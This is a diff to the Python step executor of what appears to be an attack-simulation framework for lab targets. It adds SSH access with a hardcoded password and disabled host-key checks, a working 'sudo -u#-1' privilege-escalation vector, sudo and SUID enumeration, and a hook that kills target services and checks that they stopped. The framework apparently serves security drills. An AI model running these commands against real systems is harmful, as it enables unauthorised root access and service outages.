@@ -26,10 +26,24 @@ FAIL = 'FAIL'
 
 # 提权向量注册表（§五-6 Tier2）。键=向量名，值=(探测命令, 应用命令, 判据片段)。
 # 内核向量禁止注册（口径4）。首向量 sudo-0426（实测过：ssh 会话 sudo -u#-1 → uid=0）。
+# Tier0 目标侧 uid 探测（ssh 凭据通路；无凭据靶标 rc!=0 → 不 SKIP）
+PRIVESC_ID_PROBE = ("sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
+                    "-o ConnectTimeout=5 victim@{target_ip} 'id' 2>&1")
+
+# Tier1 枚举经 ssh 通路在目标执行的包络（{cmd} 为目标侧命令）
+PRIVESC_SSH_WRAP = ("sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
+                    "-o ConnectTimeout=5 victim@{target_ip} '{cmd}' 2>&1")
+
+# 向量=「探测命令, 应用命令, 凭据通路」。通路凭据取自靶标清单标注（sshpass 免 tty）。
+# 实弹验证（2026-12-01，kali→target-csle-sudo-0426）：find -exec 与 -u#-1 均 uid=0。
+# 注意：向量在目标上下文执行——有 ssh 凭据的靶标走 sshpass 通路（无需 tty）；
+# 无凭据靶标只能经 RELAY 中继，此时 sudo 在 www-data 上下文，向量如实 FAIL。
 PRIVESC_VECTORS = {
     'sudo-0426': {
-        'probe': 'sudo -n -l 2>/dev/null | grep -q "user=OT_USER_COMMAND" || sudo -n -l 2>&1 | grep -qi "may run"',
-        'apply': "sudo -u#-1 id 2>/dev/null || sudo -u#-1 /usr/bin/id",
+        'probe': "bash -c \"sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
+                 "-o ConnectTimeout=5 victim@{target_ip} 'sudo -l' 2>&1 | grep -qiE 'may run|NOPASSWD'\"",
+        'apply': "sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
+                 "-o ConnectTimeout=5 victim@{target_ip} 'sudo -u#-1 find /tmp -exec /usr/bin/id \\;' 2>&1",
     },
 }
 
@@ -103,6 +117,11 @@ def _placeholders(step, context: dict) -> dict:
             values[str(key)] = ' '.join(str(item) for item in value)
         else:
             values[str(key)] = value
+    # 工件登记链（§六-4）：执行中 __DRILL_ARTIFACT__ 标记登记的路径，作为 {artifacts}
+    # 的默认值流入 Withdraw 清理命令；params 显式给出的工件清单优先（2026-12-01 核查修复）
+    registered = context.get('artifacts') or []
+    if registered and not values.get('artifacts'):
+        values['artifacts'] = ' '.join(str(item) for item in registered)
     source = step.source_node if hasattr(step, 'source_node') else None
     target = step.target_node if hasattr(step, 'target_node') else None
     if source is not None:
@@ -164,7 +183,7 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
 
     # ── 目标通道分发：后利用动作必须跑在目标机（经前置利用建立的中继）──
     orig_run = run_command
-    if name in ('PrivilegeEscalate', 'DegradeServices', 'Impact'):
+    if name in ('DegradeServices', 'Impact'):
         channel = (context.get('target_channel') or {})
         if not channel:
             return finish(FAIL, -1, '', '目标无可用执行通道（前置 ExploitRemoteService 未建立 RCE 中继）')
@@ -193,23 +212,31 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
         return finish(actual, rc, out, '' if actual == SUCCESS else '提权判据未满足')
 
     if hook == 'privesc':
-        rc, out = run_command('id')
-        if root_reached(out):
-            return finish(SKIP, 0, out, 'session already uid=0')
-        enum_cmd = entry.get('enum_template', 'sudo -n -l 2>&1; find / -perm -4000 -type f 2>/dev/null | head -20')
-        erc, eout = run_command(enum_cmd)
+        # Tier0 判先须查「目标侧」uid（攻击机 kali 本身是 root，查它会误判 SKIP）：
+        # 经 ssh 凭据通路在目标执行 id；无凭据通路时无法判定 → 不 SKIP，继续枚举。
+        probe_id, _ = render(PRIVESC_ID_PROBE, values)
+        rc, out = orig_run(probe_id)
+        if rc == 0 and root_reached(out):
+            return finish(SKIP, 0, out, '目标会话已是 uid=0（无需提权）')
+        # Tier1 枚举同样在目标侧执行（ssh 凭据通路）；攻击机本地枚举无意义
+        enum_tpl = entry.get('enum_template', 'sudo -l 2>&1; find / -perm -4000 -type f 2>/dev/null | head -20')
+        enum_cmd, _ = render(PRIVESC_SSH_WRAP.replace('{cmd}', enum_tpl.replace("'", "'\\''")), values)
+        erc, eout = orig_run(enum_cmd)
         chosen = (values.get('method') or '').strip() or None
         if not chosen:
-            # 自动匹配：注册表中第一个探测通过的向量（一期注册表仅 sudo-0426）
+            # 自动匹配：注册表中第一个探测通过的向量（一期注册表仅 sudo-0426）。
+            # 探测经 ssh 凭据通路在攻击机发起（orig_run），不经中继。
             for vname, vector in PRIVESC_VECTORS.items():
-                vrc, vout = run_command(vector['probe'])
+                probe_cmd, _ = render(vector['probe'], values)
+                vrc, vout = orig_run(probe_cmd)
                 if vrc == 0:
                     chosen = vname
                     break
         if not chosen or chosen not in PRIVESC_VECTORS:
             return finish(FAIL, erc, eout,
                           f'未发现可用提权向量（枚举摘要见上；指定 method={chosen or "无"}）')
-        arc, aout = run_command(PRIVESC_VECTORS[chosen]['apply'])
+        apply_cmd, _ = render(PRIVESC_VECTORS[chosen]['apply'], values)
+        arc, aout = orig_run(apply_cmd)
         if root_reached(aout):
             return finish(SUCCESS, arc, aout, '')
         return finish(FAIL, arc, eout + '\n-- 向量输出 --\n' + aout,
@@ -225,6 +252,17 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
         if suspicious and not _re.search(r'massdns|Assertion', bout):
             return finish(SUCCESS, brc, '\n'.join(suspicious), '')
         return finish(FAIL, brc, bout, '未发现诱饵/错配特征（环境欺骗维度为空）')
+
+    if hook == 'impact_probe':
+        # Impact（§五-8）：经中继 kill+清状态，再从攻击机原始通道探活确认服务已停
+        probe_cmd, _ = render('http://{target_ip}:{port}', values)
+        main_cmd, _ = render(entry['command_template'], values)
+        mrc, mout = run_command(main_cmd)                      # 中继执行（目标机）
+        arc, after = orig_run('curl -s -o /dev/null -w "%{http_code}" -m 5 ' + probe_cmd)
+        stopped = arc != 0 or after.strip() not in ('200', '301', '302')
+        out = 'after=%s rc=%s\n%s' % (after.strip(), arc, mout)
+        return finish(SUCCESS if stopped else FAIL, mrc, out,
+                      '' if stopped else '探活仍通，服务未停止')
 
     if hook == 'degrade_probe':
         probe_cmd, _ = render('http://{target_ip}:{port}', values)
